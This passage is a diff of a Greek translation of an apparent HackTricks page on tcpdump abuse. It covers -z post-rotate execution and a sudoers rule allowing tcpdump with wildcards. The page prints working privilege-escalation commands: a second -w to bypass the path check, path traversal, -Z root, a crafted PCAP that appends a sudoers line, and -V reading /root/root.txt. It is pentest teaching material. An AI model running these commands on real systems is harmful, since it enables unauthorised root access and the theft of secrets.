-- Το `-G 1` κάνει εναλλαγή κάθε δευτερόλεπτο και το `-W 1` σταματά μετά από ένα αρχείο εναλλαγής· η καταγραφή πρέπει να λάβει ένα αντίστοιχο πακέτο πριν από την εναλλαγή.<sup>[[18]](#references)</sup>
-- Το `-z <cmd>` εκτελεί την εντολή post-rotate μία φορά ανά εναλλαγή και περνά τη διαδρομή του κλειστού savefile ως όρισμα· βεβαιωθείτε ότι ο χειρισμός ορισμάτων του script/interpreter ταιριάζει με το payload σας.<sup>[[18]](#references)</sup>
+- Το `-G 1` περιστρέφει κάθε δευτερόλεπτο και το `-W 1` σταματά μετά από ένα περιστρεφόμενο αρχείο· η καταγραφή πρέπει να λάβει ένα αντίστοιχο πακέτο πριν από την περιστροφή.<sup>[[18]](#references)</sup>
+- Το `-z <cmd>` εκτελεί την εντολή μετά την περιστροφή μία φορά για κάθε περιστροφή και περνά τη διαδρομή του κλεισμένου αρχείου αποθήκευσης ως όρισμα· βεβαιωθείτε ότι ο χειρισμός ορισμάτων του σεναρίου/διερμηνευτή συμφωνεί με το payload σας.<sup>[[18]](#references)</sup>
 
 Παραλλαγές χωρίς αφαιρούμενα μέσα:
 
-- Αν έχετε οποιοδήποτε άλλο primitive για εγγραφή αρχείων (π.χ. ένα ξεχωριστό command wrapper που επιτρέπει ανακατεύθυνση εξόδου), τοποθετήστε το script σας σε γνωστή διαδρομή και ενεργοποιήστε το `-z /path/script.sh`· αν χρειάζεται, κάντε το script να εκτελεί το `/bin/sh` απευθείας.<sup>[[18]](#references)</sup>
-- Αν ένα vendor wrapper σάς επιτρέπει να επιλέξετε τη διαδρομή του αρχείου εναλλαγής, ελέγξτε αυτόν τον έλεγχο διαδρομής μόνο σε συνδυασμό με μια εντολή post-rotate που ερμηνεύει το όρισμα savefile· ο έλεγχος διαδρομής από μόνος του δεν εκτελεί τα περιεχόμενα του αρχείου.<sup>[[18]](#references)</sup>
+- Αν διαθέτετε οποιοδήποτε άλλο πρωτόγονο μέσο εγγραφής αρχείων (π.χ. ένα ξεχωριστό περίβλημα εντολών που επιτρέπει ανακατεύθυνση εξόδου), τοποθετήστε το σενάριό σας σε γνωστή διαδρομή και ενεργοποιήστε το `-z /path/script.sh`· αν χρειάζεται, κάντε το σενάριο να καλεί το `/bin/sh` από μόνο του.<sup>[[18]](#references)</sup>
+- Αν ένα περίβλημα του προμηθευτή σάς επιτρέπει να επιλέξετε τη διαδρομή περιστροφής, ελέγξτε τον έλεγχο αυτής της διαδρομής μόνο σε συνδυασμό με μια εντολή μετά την περιστροφή που ερμηνεύει το όρισμα του αρχείου αποθήκευσης· ο έλεγχος της διαδρομής από μόνος του δεν εκτελεί τα περιεχόμενα του αρχείου.<sup>[[18]](#references)</sup>
 
 ---
 
-## sudoers: tcpdump με wildcards/επιπλέον ορίσματα → αυθαίρετη εγγραφή/ανάγνωση και root
+## <span class="translation-source-anchor" id="sudoers-tcpdump-with-wildcardsadditional-args--arbitrary-writeread-and-root"></span>sudoers: tcpdump με χαρακτήρες μπαλαντέρ/πρόσθετα ορίσματα → αυθαίρετη εγγραφή/ανάγνωση και δικαιώματα root
 
-Παράδειγμα anti-pattern sudoers:<sup>[[3]](#references)</sup>
+Παράδειγμα αντενδεικτικού μοτίβου sudoers:<sup>[[3]](#references)</sup>
 
 ```text
 (ALL : ALL) NOPASSWD: /usr/bin/tcpdump -c10 -w/var/cache/captures/*/<GUID-PATTERN> -F/var/cache/captures/filter.<GUID-PATTERN>
 ```
 
-Ο κανόνας αφήνει διαθέσιμες αρκετές επιλογές στον τεκμηριωμένο parser του tcpdump:<sup>[[3]](#references)[[18]](#references)</sup>
-- Το glob `*` και τα permissive patterns περιορίζουν μόνο το πρώτο όρισμα `-w`. Το `tcpdump` δέχεται πολλές επιλογές `-w`· υπερισχύει η τελευταία.<sup>[[3]](#references)[[18]](#references)</sup>
-- Ο κανόνας δεν περιορίζει άλλες επιλογές, επομένως επιτρέπονται οι `-Z`, `-r`, `-V` κ.λπ.<sup>[[3]](#references)[[18]](#references)</sup>
+Ο κανόνας αφήνει διαθέσιμες αρκετές επιλογές σύμφωνα με τον τεκμηριωμένο αναλυτή του tcpdump:<sup>[[3]](#references)[[18]](#references)</sup>
+- Το μοτίβο `*` και τα επιτρεπτικά μοτίβα περιορίζουν μόνο το πρώτο όρισμα `-w`. Το `tcpdump` δέχεται πολλαπλές επιλογές `-w`· υπερισχύει η τελευταία.<sup>[[3]](#references)[[18]](#references)</sup>
+- Ο κανόνας δεν καθορίζει άλλες επιλογές, επομένως επιτρέπονται οι `-Z`, `-r`, `-V` κ.λπ.<sup>[[3]](#references)[[18]](#references)</sup>
 
-Οι σχετικές primitives τεκμηριώνονται παρακάτω.<sup>[[3]](#references)[[18]](#references)</sup>
-- Παράκαμψη της διαδρομής προορισμού με δεύτερη επιλογή `-w` (η πρώτη απλώς ικανοποιεί το sudoers).<sup>[[3]](#references)[[18]](#references)</sup>
+Τα σχετικά πρωτόγονα μέσα τεκμηριώνονται παρακάτω.<sup>[[3]](#references)[[18]](#references)</sup>
+- Παράκαμψη της διαδρομής προορισμού με δεύτερο `-w` (το πρώτο απλώς ικανοποιεί το sudoers).<sup>[[3]](#references)[[18]](#references)</sup>
 
 ```bash
 sudo tcpdump -c10 -w/var/cache/captures/a/ \
@@ -244,7 +244,7 @@ sudo tcpdump -c10 -w/var/cache/captures/a/ \
   -F /var/cache/captures/filter.aaaaaaaa-aaaa-aaaa-aaaa-aaaaaaaaaaaa
 ```
 
-- Path traversal μέσα στο πρώτο `-w` για να διαφύγετε από το περιορισμένο δέντρο.<sup>[[3]](#references)</sup>
+- Διάσχιση διαδρομής μέσα στο πρώτο `-w`, για έξοδο από το περιορισμένο δέντρο.<sup>[[3]](#references)</sup>
 
 ```bash
 sudo tcpdump -c10 \
@@ -252,7 +252,7 @@ sudo tcpdump -c10 \
   -F/var/cache/captures/filter.aaaaaaaa-aaaa-aaaa-aaaa-aaaaaaaaaaaa
 ```
 
-- Επιβάλετε την ιδιοκτησία των αρχείων εξόδου με `-Z root` (δημιουργεί αρχεία με ιδιοκτήτη root οπουδήποτε).<sup>[[3]](#references)[[18]](#references)</sup>
+- Επιβολή ιδιοκτησίας εξόδου με `-Z root` (δημιουργεί αρχεία ιδιοκτησίας root οπουδήποτε).<sup>[[3]](#references)[[18]](#references)</sup>
 
 ```bash
 sudo tcpdump -c10 -w/var/cache/captures/a/ -Z root \
@@ -260,10 +260,10 @@ sudo tcpdump -c10 -w/var/cache/captures/a/ -Z root \
   -F /var/cache/captures/filter.aaaaaaaa-aaaa-aaaa-aaaa-aaaaaaaaaaaa
 ```
 
-- Εγγραφή αυθαίρετου περιεχομένου με επανάληψη ενός ειδικά διαμορφωμένου PCAP μέσω `-r` (π.χ. για προσθήκη μιας γραμμής sudoers).<sup>[[3]](#references)[[18]](#references)</sup>
+- Εγγραφή αυθαίρετου περιεχομένου με επαναφορά ενός κατασκευασμένου PCAP μέσω του `-r` (π.χ. για προσθήκη μιας γραμμής sudoers).<sup>[[3]](#references)[[18]](#references)</sup>
 
 <details>
-<summary>Δημιουργήστε ένα PCAP που περιέχει το ακριβές ASCII payload και γράψτε το ως root</summary>
+<summary>Δημιουργήστε ένα PCAP που περιέχει ακριβώς το ωφέλιμο φορτίο ASCII και γράψτε το ως root</summary>
 
 ```bash
 # On attacker box: craft a UDP packet stream that carries the target line
@@ -279,7 +279,7 @@ sudo tcpdump -c10 -w/var/cache/captures/a/ -Z root \
 
 </details>
 
-- Ανάγνωση αυθαίρετου αρχείου/secret leak με `-V <file>` (ερμηνεύει μια λίστα savefiles). Τα διαγνωστικά σφάλματος συχνά επαναλαμβάνουν γραμμές, προκαλώντας leak περιεχομένου.<sup>[[3]](#references)[[18]](#references)</sup>
+- Ανάγνωση αυθαίρετων αρχείων/διαρροή μυστικών με το `-V <file>` (ερμηνεύει μια λίστα αρχείων αποθήκευσης). Τα διαγνωστικά σφάλματος συχνά επαναλαμβάνουν γραμμές, διαρρέοντας περιεχόμενο.<sup>[[3]](#references)[[18]](#references)</sup>
 
 ```bash
 sudo tcpdump -c10 -w/var/cache/captures/a/ -V /root/root.txt \
@@ -293,21 +293,21 @@ sudo tcpdump -c10 -w/var/cache/captures/a/ -V /root/root.txt \
 
 - [1] [GTFOBins - tcpdump](https://gtfobins.github.io/gtfobins/tcpdump/)
 - [2] [GTFOBins - zip](https://gtfobins.github.io/gtfobins/zip/)
-- [3] [0xdf - HTB Dump: Εισαγωγή argument στο zip για RCE + λανθασμένη ρύθμιση sudo στο tcpdump για privesc](https://0xdf.gitlab.io/2025/11/04/htb-dump.html)
-- [4] [FiberGateway GR241AG - Πλήρης αλυσίδα exploit](https://r0ny.net/FiberGateway-GR241AG-Full-Exploit-Chain/)
-- [5] [Elastic - Εντοπίστηκε πιθανό Shell μέσω Wildcard Injection](https://www.elastic.co/guide/en/security/current/prebuilt-rule-8-19-20-potential-shell-via-wildcard-injection-detected.html)
-- [6] [Επιστροφή στο μέλλον: Τα Unix wildcards εκτός ελέγχου (DefenseCode)](https://www.exploit-db.com/papers/33930)
+- [3] [0xdf - HTB Dump: έγχυση ορισμάτων Zip για RCE + κλιμάκωση προνομίων λόγω εσφαλμένης ρύθμισης sudo του tcpdump](https://0xdf.gitlab.io/2025/11/04/htb-dump.html)
+- [4] [FiberGateway GR241AG - Πλήρης αλυσίδα εκμετάλλευσης](https://r0ny.net/FiberGateway-GR241AG-Full-Exploit-Chain/)
+- [5] [Elastic - Εντοπίστηκε πιθανό κέλυφος μέσω έγχυσης χαρακτήρων μπαλαντέρ](https://www.elastic.co/guide/en/security/current/prebuilt-rule-8-19-20-potential-shell-via-wildcard-injection-detected.html)
+- [6] [Επιστροφή στο μέλλον: Οι χαρακτήρες μπαλαντέρ του Unix ανεξέλεγκτοι (DefenseCode)](https://www.exploit-db.com/papers/33930)
 - [7] [wildpwn](https://github.com/localh0t/wildpwn)
-- [8] [GNU Coreutils - κλήση `chown`](https://www.gnu.org/software/coreutils/manual/html_node/chown-invocation.html)
-- [9] [GNU Coreutils - κλήση `chmod`](https://www.gnu.org/software/coreutils/manual/html_node/chmod-invocation.html)
-- [10] [GNU tar checkpoints](https://www.gnu.org/software/tar/manual/html_section/checkpoints.html)
-- [11] [Εγχειρίδιο bsdtar(1)](https://man.freebsd.org/cgi/man.cgi?query=bsdtar&sektion=1)
-- [12] [Εγχειρίδιο rsync(1)](https://download.samba.org/pub/rsync/rsync.1)
-- [13] [Σύνταξη γραμμής εντολών 7-Zip](https://7-zip.opensource.jp/chm/cmdline/syntax.htm)
+- [8] [κλήση του GNU Coreutils `chown`](https://www.gnu.org/software/coreutils/manual/html_node/chown-invocation.html)
+- [9] [κλήση του GNU Coreutils `chmod`](https://www.gnu.org/software/coreutils/manual/html_node/chmod-invocation.html)
+- [10] [σημεία ελέγχου του GNU tar](https://www.gnu.org/software/tar/manual/html_section/checkpoints.html)
+- [11] [εγχειρίδιο bsdtar(1)](https://man.freebsd.org/cgi/man.cgi?query=bsdtar&sektion=1)
+- [12] [εγχειρίδιο rsync(1)](https://download.samba.org/pub/rsync/rsync.1)
+- [13] [σύνταξη γραμμής εντολών του 7-Zip](https://7-zip.opensource.jp/chm/cmdline/syntax.htm)
 - [14] [pspy](https://github.com/DominicBreuker/pspy)
-- [15] [Εγχειρίδιο flock(1)](https://kernel.googlesource.com/pub/scm/utils/util-linux/util-linux/+/refs/tags/v2.41.1/sys-utils/flock.1.adoc)
-- [16] [Τεκμηρίωση ρυθμίσεων Git](https://git-scm.com/docs/git-config)
-- [17] [Εγχειρίδιο OpenBSD `scp`](https://man.openbsd.org/scp)
-- [18] [Εγχειρίδιο tcpdump(8)](https://man7.org/linux/man-pages/man8/tcpdump.8.html)
+- [15] [εγχειρίδιο flock(1)](https://kernel.googlesource.com/pub/scm/utils/util-linux/util-linux/+/refs/tags/v2.41.1/sys-utils/flock.1.adoc)
+- [16] [Git configuration documentation](https://git-scm.com/docs/git-config)
+- [17] [εγχειρίδιο του OpenBSD `scp`](https://man.openbsd.org/scp)
+- [18] [εγχειρίδιο tcpdump(8)](https://man7.org/linux/man-pages/man8/tcpdump.8.html)
 
 {{#include ../../banners/hacktricks-training.md}}
